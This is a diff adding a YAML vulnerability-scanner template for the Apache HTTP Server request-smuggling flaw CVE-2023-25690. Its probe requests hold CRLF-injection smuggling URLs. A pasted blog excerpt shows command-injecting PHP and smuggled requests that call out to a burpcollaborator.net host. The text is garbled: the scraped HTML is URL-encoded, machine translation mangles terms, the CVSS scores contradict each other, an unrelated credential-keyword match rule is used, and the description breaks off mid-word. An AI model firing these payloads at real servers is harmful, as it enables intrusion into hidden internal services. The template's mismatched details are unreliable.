@@ -1,0 +1,216 @@
+Id:
+VulnIde: 'vuln-Tss-5673'
+Name: 'CVE-2023-25690-Apache HTTP Server 存在请求走私漏洞'
+CVEId: 'CVE-2023-25690'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/SMUGGLED'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      %3C/pre%3E
+      %3Cp%3E其中编码的URL被解码为有效的HTTP语法，导致后台将解码的数据视为第二个请求。%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240627/1719422138793264.png" alt="image"%3E%3Cbr%3E
+      %3C!-- raw HTML omitted --%3E%3Cbr%3E
+      假设我们的内部应用程序具有以下密码：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#Internal secret functionality
+      if(isset($_GET['secret'])){
+      $secret = $_GET['secret'];
+      shell_exec('nslookup ' . $secret);
+      }
+      %3C/pre%3E
+      %3Cp%3E通过以下前置，我们能够将第二个请求发送到隐藏功能：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E HTTP/1.1\r\nHost: localhost\r\n\r\nGET /categories.php?secret=im8uzc5sbq7xasyxk5yhfc734uaky9.burpcollaborator.net
+      %20HTTP/1.1%0d%0aHost:%20localhost%0d%0a%0d%0aGET%20/categories.php?secret=im8uzc5sbq7xasyxk5yhfc734uaky9.burpcollaborator.net
+      %3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /categories/1%20HTTP/1.1%0d%0aHost:%20localhost%0d%0a%0d%0aGET%20/categories.php%3fsecret%3dq0r2dkj0pyl5o0c5ydcptklbi2otci.burpcollaborator.net HTTP/1.1
+      Host: 192.168.1.103
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.45 Safari/537.36
+      %3C/pre%3E
+      %3Cp%3E并检索打嗝合作者的请求：%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240627/1719422138283435.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E补丁 ：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E[https://github.com/apache/httpd/commit/8789f6bb926fa4c33b4231a8444340515c82bdff]（https://github.com/apache/httpd/commit/8789f6bb926fa4c33b4231a8444340515c82bdff）%3C/li%3E
+      %3Cli%3E[https://github.com/apache/httpd/commit/8b93a6512f14f5f68887ddfe677e91233ed79fb0]（https://github.com/apache/httpd/commit/8b93a6512f14f5f68887ddfe677e91233ed79fb0）%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E##影响%3Cbr%3E
+      该漏洞的影响在于，它允许攻击者瞄准和访问反向代理隐藏的内部应用程序，可能导致未经授权的访问、数据泄露或进一步利用。%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE 2023 25690 - Proof of Concept
+      **Published: 7 March 2023**
+      | Base score | Confidentiality | Integrity impact  | Availability impact |
+      | -------- | -------- | -------- | -------- |
+      | 9.8 | High | High | High |
+      ## Table of contents
+      * [Advisory Description](#advisory-description)
+      * [Vulnerable Apache Configuration Breakdown](#vulnerable-apache-configuration-breakdown)
+      * [Data Flow](#data-flow)
+      * [Lab Setup](#lab-setup)
+      * [HTTP Request Splitting causing HTTP Request Smuggling on backend service](#http-request-splitting-causing-http-request-smuggling-on-backend-service)
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/categories/1%20HTTP/1.1%0d%0aFoo:%20baarr'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.45 Safari/537.36
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/categories/1%20HTTP/1.1%0d%0aHost:%20localhost%0d%0a%0d%0aGET%20/SMUGGLED'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.45 Safari/537.36
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/categories.php?id=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-25690-Apache HTTP Server 存在请求走私漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE 2023 25690 -概念验证%3Cbr%3E
+  ** 发布日期：2023年3月7日 **%3C/p%3E
+  %3Ctable%3E
+  %3Cthead%3E
+  %3Ctr%3E
+  %3Cth%3E基础分数%3C/th%3E
+  %3Cth%3E保密%3C/th%3E
+  %3Cth%3E诚信影响%3C/th%3E
+  %3Cth%3E可用性影响%3C/th%3E
+  %3C/tr%3E
+  %3C/thead%3E
+  %3Ctbody%3E
+  %3Ctr%3E
+  %3Ctd%3E9.8%3C/td%3E
+  %3Ctd%3E高%3C/td%3E
+  %3Ctd%3E高%3C/td%3E
+  %3Ctd%3E高%3C/td%3E
+  %3C/tr%3E
+  %3C/tbody%3E
+  %3C/table%3E
+  %3Cp%3E##目录%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E[咨询描述]（#咨询描述）%3C/li%3E
+  %3Cli%3E[易受攻击的Apache配置崩溃]（#updatable-apache-配置-崩溃）
+  %3Cul%3E
+  %3Cli%3E[数据流]（#data-stream）%3C/li%3E
+  %3C/ul%3E
+  %3C/li%3E
+  %3Cli%3E%3Ca href="#lab-setup"%3E实验室设置%3C/a%3E%3C/li%3E
+  %3Cli%3E[HTTP请求拆分导致后台服务上的HTTP请求走私]（#http-请求-splitting-causing-http-请求-smuggling-on-backend-service）
+  %3Cul%3E
+  %3Cli%3E[识别CRLF注射]（#识别CRLF注射）%3C/li%3E
+  %3Cli%3E[通过头部注入的内部HTTP请求走私]（#internal-http-请求-走私-via-header-注入）%3C/li%3E
+  %3C/ul%3E
+  %3C/li%3E
+  %3Cli%3E[影响]（#影响）%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E#咨询描述%3Cbr%3E
+  Apache HTTserver版本 %3Cstrong%3E2.4.0%3C/strong%3E 到 %3Cstrong%3E2.4.55%3C/strong%3E 上的某些 ** mo_代理配置 ** 允许 ** HTTHELP Smuggling攻击 **。当与某种形式的RewriteRule或ProxyPassMatch一起启用时，收件箱会受到影响，其中非特定模式与用户提供的请求目标（URL）数据的某一部分相匹配，然后使用 ** 变量替换 ** 重新插入代理的请求目标。例如，类似于：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3ERewriteEngine on 
+  Rewrit
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-9901）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109901
+  https://github.com/dhmosfunk/CVE-2023-25690-POC
+  https://ubuntu.com/security/CVE-2023-25690
+  https://ubuntu.com/security/CVE-2023-25690%3C/a%3E
+  https://httpd.apache.org/docs/2.4/mod/mod_rewrite.html]（https://httpd.apache.org/docs/2.4/mod/mod_rewrite.html）%3C!--
+PocType: yaml
+PocNum: 4
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-25690-Apache HTTP Server 存在请求走私漏洞
+    Description: |
+      【语料描述】CVE-2023-25690-Apache HTTP Server 存在请求走私漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE 2023 25690 -概念验证%3Cbr%3E
+      ** 发布日期：2023年3月7日 **%3C/p%3E
+      %3Ctable%3E
+      %3Cthead%3E
+      %3Ctr%3E
+      %3Cth%3E基础分数%3C/th%3E
+      %3Cth%3E保密%3C/th%3E
+      %3Cth%3E诚信影响%3C/th%3E
+      %3Cth%3E可用性影响%3C/th%3E
+      %3C/tr%3E
+      %3C/thead%3E
+      %3Ctbody%3E
+      %3Ctr%3E
+      %3Ctd%3E9.8%3C/td%3E
+      %3Ctd%3E高%3C/td%3E
+      %3Ctd%3E高%3C/td%3E
+      %3Ctd%3E高%3C/td%3E
+      %3C/tr%3E
+      %3C/tbody%3E
+      %3C/table%3E
+      %3Cp%3E##目录%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E[咨询描述]（#咨询描述）%3C/li%3E
+      %3Cli%3E[易受攻击的Apache配置崩溃]（#updatable-apache-配置-崩溃）
+      %3Cul%3E
+      %3Cli%3E[数据流]（#data-stream）%3C/li%3E
+      %3C/ul%3E
+      %3C/li%3E
+      %3Cli%3E%3Ca href="#lab-setup"%3E实验室设置%3C/a%3E%3C/li%3E
+      %3Cli%3E[HTTP请求拆分导致后台服务上的HTTP请求走私]（#http-请求-splitting-causing-http-请求-smuggling-on-backend-service）
+      %3Cul%3E
+      %3Cli%3E[识别CRLF注射]（#识别CRLF注射）%3C/li%3E
+      %3Cli%3E[通过头部注入的内部HTTP请求走私]（#internal-http-请求-走私-via-header-注入）%3C/li%3E
+      %3C/ul%3E
+      %3C/li%3E
+      %3Cli%3E[影响]（#影响）%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E#咨询描述%3Cbr%3E
+      Apache HTTserver版本 %3Cstrong%3E2.4.0%3C/strong%3E 到 %3Cstrong%3E2.4.55%3C/strong%3E 上的某些 ** mo_代理配置 ** 允许 ** HTTHELP Smuggling攻击 **。当与某种形式的RewriteRule或ProxyPassMatch一起启用时，收件箱会受到影响，其中非特定模式与用户提供的请求目标（URL）数据的某一部分相匹配，然后使用 ** 变量替换 ** 重新插入代理的请求目标。例如，类似于：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3ERewriteEngine on 
+      Rewrit
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-9901）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-9901)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-9901). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
